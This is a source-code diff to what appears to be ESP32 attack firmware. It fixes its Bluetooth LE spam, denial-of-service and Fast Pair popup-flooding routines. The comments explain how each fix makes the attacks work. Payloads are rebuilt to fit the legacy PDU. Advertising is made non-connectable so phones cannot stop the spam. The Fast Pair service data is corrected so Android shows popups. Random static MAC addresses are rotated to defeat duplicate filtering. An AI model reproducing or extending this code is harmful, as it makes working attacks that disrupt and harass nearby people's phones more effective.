@@ -32,6 +32,10 @@
 
 int showSubMenu(const char *title, const char *options[], int optionCount);
 
+// Defined near the FastPair section; declared here because the popup spam path
+// uses it long before its definition.
+static void bleSuiteApplyRandomAddress(const uint8_t *mac);
+
 extern tft_logger tft;
 extern BruceConfig bruceConfig;
 extern volatile int tftWidth;
@@ -308,7 +312,16 @@ bool BLEStateManager::initBLE(const String &name, int powerLevel) {
         return false;
     }
 
-    NimBLEDevice::setPower((esp_power_level_t)powerLevel);
+    // powerLevel arrives as an esp_power_level_t *index* (ESP_PWR_LVL_P9 == 11),
+    // but NimBLEDevice::setPower(int8_t dbm) reads its argument as dBm — so every
+    // caller asking for "+9 dBm" was actually requesting +11 dBm and relying on
+    // the controller to clamp. BleSpam already uses the enhanced API for this;
+    // do the same here so both paths agree.
+    if (esp_ble_tx_power_set_enhanced(ESP_BLE_ENHANCED_PWR_TYPE_ADV, 0, (esp_power_level_t)powerLevel) !=
+        ESP_OK) {
+        esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_ADV, (esp_power_level_t)powerLevel);
+    }
+    esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_DEFAULT, (esp_power_level_t)powerLevel);
 
     currentDeviceName = name;
     bleInitialized = true;
@@ -2502,10 +2515,23 @@ bool MultiConnectionAttack::advertisingSpamSingle(NimBLEAddress target) {
     NimBLEAdvertising *pAdvertising = NimBLEDevice::getAdvertising();
     if (!pAdvertising) return false;
 
+    // Build the payload as one explicit AD sequence. The three separate helpers
+    // (manufacturer data + name + 128-bit UUID) together need 42 bytes, and
+    // NimBLE silently rejects whatever does not fit in the 31-byte legacy PDU —
+    // every return value was ignored, so the UUID and part of the name never
+    // reached the air while the UI counted a batch anyway.
+    BLEAdvertisementData adv;
+    adv.setFlags(0x06);
     uint8_t bruceData[] = {0xFF, 0xFF, 'B', 'R', 'U', 'C', 'E'};
-    pAdvertising->setManufacturerData(bruceData, sizeof(bruceData));
-    pAdvertising->setName("Bruce-Spammer");
-    pAdvertising->addServiceUUID(NimBLEUUID("12345678-1234-5678-1234-567812345678"));
+    adv.setManufacturerData(bruceData, sizeof(bruceData));
+    adv.setName("Bruce-Spammer");
+    pAdvertising->setAdvertisementData(adv);
+    // Non-connectable: a connectable spam keeps the Flags AD element mandatory
+    // and stops advertising the moment a peer connects, which silently ends the
+    // attack while the UI still reports success. Discoverable must be NON too,
+    // or NimBLE picks ADV_SCAN_IND (still scannable, still wants Flags).
+    pAdvertising->setConnectableMode(BLE_GAP_CONN_MODE_NON);
+    pAdvertising->setDiscoverableMode(BLE_GAP_DISC_MODE_NON);
 
     if (!pAdvertising->start(0)) {
         // Advertising refused: a bare "success" here would report a spam that
@@ -2531,9 +2557,10 @@ bool MultiConnectionAttack::advertisingSpam(std::vector<NimBLEAddress> targets) 
         if (check(EscPress)) break;
         for (auto &target : targets) {
             if (check(EscPress)) break;
-            advertisingSpamSingle(target);
+            // Count only batches the host actually accepted; the old counter
+            // incremented once per loop iteration regardless of start().
+            if (advertisingSpamSingle(target)) spamCount++;
         }
-        spamCount++;
         if (spamCount % 10 == 0)
             showAttackProgress(
                 String("Spammed " + String(spamCount) + " advertisements").c_str(), TFT_YELLOW
@@ -3056,10 +3083,21 @@ bool DoSAttackServiceClass::advertisingSpam(NimBLEAddress target) {
         return false;
     }
 
+    // One explicit AD sequence. Manufacturer data (12 B) + the 15-byte name plus
+    // a 128-bit UUID (18 B) overflows the 31-byte legacy PDU, and NimBLE drops
+    // the overflow without an error the caller ever checked.
+    BLEAdvertisementData adv;
+    adv.setFlags(0x06);
     uint8_t spamData[] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
-    pAdvertising->setManufacturerData(spamData, sizeof(spamData));
-    pAdvertising->setName("Bruce-Spammer");
-    pAdvertising->addServiceUUID(NimBLEUUID("12345678-1234-5678-1234-567812345678"));
+    adv.setManufacturerData(spamData, sizeof(spamData));
+    adv.setName("Bruce-Spammer");
+    pAdvertising->setAdvertisementData(adv);
+    // Non-connectable: with a connectable advertiser a single willing peer ends
+    // the spam by connecting, and the Flags element becomes mandatory in a PDU
+    // that has no room left for it. Discoverable NON as well, otherwise NimBLE
+    // falls back to ADV_SCAN_IND.
+    pAdvertising->setConnectableMode(BLE_GAP_CONN_MODE_NON);
+    pAdvertising->setDiscoverableMode(BLE_GAP_DISC_MODE_NON);
 
     const int SPAM_DURATION = 10000;
     unsigned long startTime = millis();
@@ -3546,10 +3584,27 @@ void FastPairExploitEngine::spamFastPairPopups(FastPairPopupType popupType, int 
         if (pAdvertising) {
             uint8_t fpData[14];
             createFastPairAdvertisement(fpData, modelId);
-            pAdvertising->setManufacturerData(fpData, sizeof(fpData));
-            pAdvertising->start(0);
+            // createFastPairAdvertisement() already returns a complete AD
+            // sequence: `03 03 2C FE` (16-bit service UUID list) followed by
+            // `06 16 2C FE <model>` (service data for 0xFE2C). Feeding that into
+            // setManufacturerData() wrapped it a second time as manufacturer data
+            // for the made-up company 0x0303, so Android's Fast Pair parser never
+            // saw service data 0xFE2C and no popup could ever appear.
+            BLEAdvertisementData adv;
+            adv.addData(fpData, sizeof(fpData));
+            // The random address was generated above and then thrown away, so
+            // every packet went out on the same MAC and Android's duplicate
+            // filter collapsed the whole run into one advertisement.
+            bleSuiteApplyRandomAddress(mac);
+            pAdvertising->setAdvertisementData(adv);
+            // FastPair popups are broadcast-only; a connectable advertiser would
+            // let a phone connect and silence the spam for the rest of the run.
+            pAdvertising->setConnectableMode(BLE_GAP_CONN_MODE_NON);
+            pAdvertising->setDiscoverableMode(BLE_GAP_DISC_MODE_NON);
+            bool started = pAdvertising->start(0);
             delay(20);
             pAdvertising->stop();
+            if (!started) continue;
         }
 
         BLEStateManager::deinitBLE(true);
@@ -3950,7 +4005,33 @@ void FastPairExploitEngine::logExploitResult(NimBLEAddress target, FastPairExplo
 
 void FastPairExploitEngine::generateRandomMac(uint8_t *mac) {
     esp_fill_random(mac, 6);
-    mac[0] = (mac[0] & 0xFE) | 0x02;
+    // mac[] is MSB-first. A BLE random *static* address has its two most
+    // significant bits set, so the mask belongs on mac[0]. The old
+    // (mac[0] & 0xFE) | 0x02 produced a non-resolvable private address, which the
+    // controller refuses to advertise with.
+    mac[0] = (mac[0] & 0x3F) | 0xC0;
+}
+
+// Applies a random static address to the advertising instance. Mirrors
+// ble_spam's bleSpamSetMac(): ble_hs_id_set_rnd() takes the address
+// little-endian, and the own-address type must be RANDOM or the call is ignored.
+static void bleSuiteApplyRandomAddress(const uint8_t *mac) {
+#ifdef CONFIG_BT_NIMBLE_ENABLED
+    uint8_t addr_le[6];
+    addr_le[0] = mac[5];
+    addr_le[1] = mac[4];
+    addr_le[2] = mac[3];
+    addr_le[3] = mac[2];
+    addr_le[4] = mac[1];
+    addr_le[5] = (mac[0] & 0x3F) | 0xC0;
+    ble_hs_id_set_rnd(addr_le);
+    NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM);
+#else
+    uint8_t addr[6];
+    memcpy(addr, mac, 6);
+    addr[5] |= 0xC0;
+    esp_ble_gap_set_rand_addr(addr);
+#endif
 }
 
 //=============================================================================
